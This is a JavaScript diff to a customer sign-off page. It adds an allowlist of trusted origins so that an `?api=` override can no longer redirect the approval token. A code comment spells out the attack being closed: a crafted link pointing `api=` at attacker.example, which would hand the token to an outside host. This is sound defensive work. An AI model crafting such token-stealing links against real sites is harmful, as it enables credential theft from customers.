@@ -1,5 +1,17 @@
 import { sanitizeString } from "./utils/sanitize.js";
 
+// Origins this page is allowed to send the approval token / customer data to
+// via the `?api=` override. Without this allowlist, a link like
+// `https://www.tradeflow-llc.com/signoff?token=...&api=https://attacker.example/x`
+// rendered the genuine, correctly-branded page on the genuine domain and
+// handed the approval token to the attacker -- a link-only attack (no XSS
+// needed) that could be pasted straight into a text message.
+const DEFAULT_API_PATH = "/api/customer-signoffs";
+const TRUSTED_API_ORIGINS = new Set([
+  new URL(window.location.href).origin,
+  "https://api.tradeflow-llc.com"
+]);
+
 const elements = {
   approvalForm: document.getElementById("approvalForm"),
   approveButton: document.getElementById("approveButton"),
@@ -36,7 +48,7 @@ async function bootstrap() {
 
   try {
     state.token = token;
-    state.apiUrl = resolveApiUrl(rawApi || "/api/customer-signoffs");
+    state.apiUrl = resolveApiUrl(rawApi || DEFAULT_API_PATH);
     setBusy(false);
     showLoading(true);
 
@@ -538,6 +550,11 @@ async function fetchJson(url, { method = "GET", body = undefined } = {}) {
 function resolveApiUrl(rawApi) {
   const apiUrl = new URL(rawApi, window.location.href);
   apiUrl.hash = "";
+
+  if (!TRUSTED_API_ORIGINS.has(apiUrl.origin)) {
+    return new URL(DEFAULT_API_PATH, window.location.href);
+  }
+
   return apiUrl;
 }
 
